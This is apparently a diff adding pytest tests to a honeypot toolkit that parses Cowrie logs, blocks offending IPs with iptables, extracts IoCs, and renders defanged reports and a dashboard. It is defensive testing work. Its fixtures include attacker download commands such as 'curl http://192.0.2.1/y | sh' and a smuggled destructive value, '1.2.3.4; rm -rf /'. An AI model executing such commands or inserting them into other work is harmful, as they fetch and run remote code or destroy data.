@@ -138,3 +138,143 @@ def test_credentials_kept_in_time_order(tmp_path):
     ])
     s = log_parser.build_sessions(log_parser.read_events([path]))
     assert s["credentials"].iloc[0] == ["root:a", "admin:admin", "root:b"]
+
+
+# --- IPS lifecycle -----------------------------------------------------------------------
+
+def test_fetch_detection_uses_word_boundaries(tmp_path):
+    events = [ev("cowrie.command.input", session="c1", ip="198.51.100.30", input="cat /var/log/securl.log"),
+              ev("cowrie.command.input", session="c2", ip="198.51.100.31", input="cd /tmp; busybox tftp -g 192.0.2.1")]
+    sessions = log_parser.build_sessions(log_parser.read_events([write_events(tmp_path, events)]))
+    assert ips_blocker.select_offenders(sessions, 5, []) == {"198.51.100.31": "payload_download"}
+
+
+def test_released_ip_needs_new_activity_to_be_reblocked(tmp_path):
+    events = [ev("cowrie.command.input", session="old", ip="198.51.100.40", t="2026-01-01T00:00:00+00:00",
+                 input="wget http://192.0.2.1/x")]
+    sessions = log_parser.build_sessions(log_parser.read_events([write_events(tmp_path, events)]))
+    released = {"198.51.100.40": "2026-01-02T00:00:00+00:00"}
+    assert ips_blocker.select_offenders(sessions, 5, [], released) == {}
+
+    events.append(ev("cowrie.command.input", session="new", ip="198.51.100.40", t="2026-01-03T00:00:00+00:00",
+                     input="curl http://192.0.2.1/y | sh"))
+    sessions = log_parser.build_sessions(log_parser.read_events([write_events(tmp_path, events)]))
+    assert ips_blocker.select_offenders(sessions, 5, [], released) == {"198.51.100.40": "payload_download"}
+
+
+def _fake_iptables(monkeypatch):
+    """Stand-in for iptables that keeps rules in a set, so apply paths run without root."""
+    rules: set[str] = set()
+
+    def run(cmd, **_):
+        action, ip = cmd[2], cmd[5]
+        rc = 0
+        if action == "-C":
+            rc = 0 if ip in rules else 1
+        elif action == "-A":
+            rules.add(ip)
+        elif action == "-D":
+            rc = 0 if ip in rules else 1
+            rules.discard(ip)
+        return type("R", (), {"returncode": rc})()
+
+    monkeypatch.setattr(ips_blocker.subprocess, "run", run)
+    return rules
+
+
+def test_unblock_and_list(tmp_path, monkeypatch, capsys):
+    rules = _fake_iptables(monkeypatch)
+    state = tmp_path / "blocked.json"
+    rules.add("198.51.100.50")
+    state.write_text(json.dumps({"198.51.100.50": {"reason": "x", "blocked_at": "2026-01-01T00:00:00+00:00"}}))
+
+    ips_blocker.main(["--list", "--state", str(state)])
+    assert "198.51.100.50" in capsys.readouterr().out
+
+    ips_blocker.main(["--unblock", "198.51.100.50", "--state", str(state)])  # dry run
+    assert json.loads(state.read_text()) != {} and "198.51.100.50" in rules
+
+    ips_blocker.main(["--unblock", "198.51.100.50", "--state", str(state), "--apply"])
+    assert json.loads(state.read_text()) == {}
+    assert "198.51.100.50" not in rules
+    assert "198.51.100.50" in json.loads((tmp_path / "released.json").read_text())
+
+
+def test_unblock_rejects_non_ip(tmp_path):
+    import pytest
+    with pytest.raises(SystemExit):
+        ips_blocker.main(["--unblock", "1.2.3.4; rm -rf /", "--state", str(tmp_path / "b.json"), "--apply"])
+
+
+def test_expire_days_releases_old_blocks_only(tmp_path, monkeypatch):
+    rules = _fake_iptables(monkeypatch)
+    state = tmp_path / "blocked.json"
+    state.write_text(json.dumps({
+        "198.51.100.60": {"reason": "x", "blocked_at": "2020-01-01T00:00:00+00:00"},
+        "198.51.100.61": {"reason": "x", "blocked_at": "2999-01-01T00:00:00+00:00"},
+    }))
+    empty = write_events(tmp_path, [])
+    ips_blocker.main(["--input", str(empty), "--state", str(state), "--whitelist", str(tmp_path / "none"),
+                      "--expire-days", "30", "--apply"])
+    assert set(json.loads(state.read_text())) == {"198.51.100.61"}
+    assert rules == {"198.51.100.61"}
+    assert "198.51.100.60" in json.loads((tmp_path / "released.json").read_text())
+
+
+# --- IoCs, feed, report, dashboard -------------------------------------------------------
+
+def test_timeline_is_continuous():
+    sessions = log_parser.build_sessions(log_parser.read_events([SAMPLE]))
+    tl = ioc_extractor.extract_iocs(sessions)["timeline"]
+    assert sum(t["sessions"] for t in tl) == len(sessions)
+    assert any(t["sessions"] == 0 for t in tl)  # gaps are filled, not skipped
+
+
+def test_feed_csv(tmp_path):
+    import csv
+    sessions = log_parser.build_sessions(log_parser.read_events([SAMPLE]))
+    iocs = ioc_extractor.extract_iocs(sessions)
+    out = tmp_path / "feed.csv"
+    n = ioc_extractor.write_feed(iocs, out)
+    rows = list(csv.DictReader(out.open()))
+    assert len(rows) == n
+    types = {r["type"] for r in rows}
+    assert {"ipv4", "url", "sha256"} <= types
+
+
+def test_sessions_json_round_trip(tmp_path):
+    sessions = log_parser.build_sessions(log_parser.read_events([SAMPLE]))
+    out = tmp_path / "s.json"
+    log_parser.save_sessions(sessions, out)
+    back = log_parser.load_sessions(out)
+    assert ioc_extractor.extract_iocs(back)["summary"] == ioc_extractor.extract_iocs(sessions)["summary"]
+
+
+def test_report_renders_and_defangs(tmp_path):
+    import report
+    sessions = log_parser.build_sessions(log_parser.read_events([SAMPLE]))
+    md = report.render(ioc_extractor.extract_iocs(sessions), {"198.51.100.10": {"reason": "r", "blocked_at": "t"}}, "T")
+    assert md.startswith("# T")
+    assert "hxxp://192[.]0[.]2[.]50/bins/x.arm7" in md
+    assert "http://192.0.2.50" not in md
+    assert "[T1105](https://attack.mitre.org/techniques/T1105/)" in md
+    assert "## Blocked IPs" in md
+    assert "No sessions" in report.render(ioc_extractor.extract_iocs(sessions.iloc[0:0]), {}, "T")
+
+
+def test_report_cli_needs_iocs(tmp_path):
+    import pytest
+
+    import report
+    with pytest.raises(SystemExit):
+        report.main(["--iocs", str(tmp_path / "missing.json")])
+
+
+def test_dashboard_reports_corrupt_file(tmp_path, monkeypatch):
+    (tmp_path / "iocs.json").write_text('{"summary": ')  # e.g. read mid-write
+    sys.path.insert(0, str(ROOT / "dashboard"))
+    import app as dashboard
+    monkeypatch.setattr(dashboard, "DATA", tmp_path)
+    r = dashboard.app.test_client().get("/api/iocs")
+    assert r.status_code == 503 and "error" in r.get_json()
+    assert dashboard.app.test_client().get("/static/d3.v7.min.js").status_code == 200
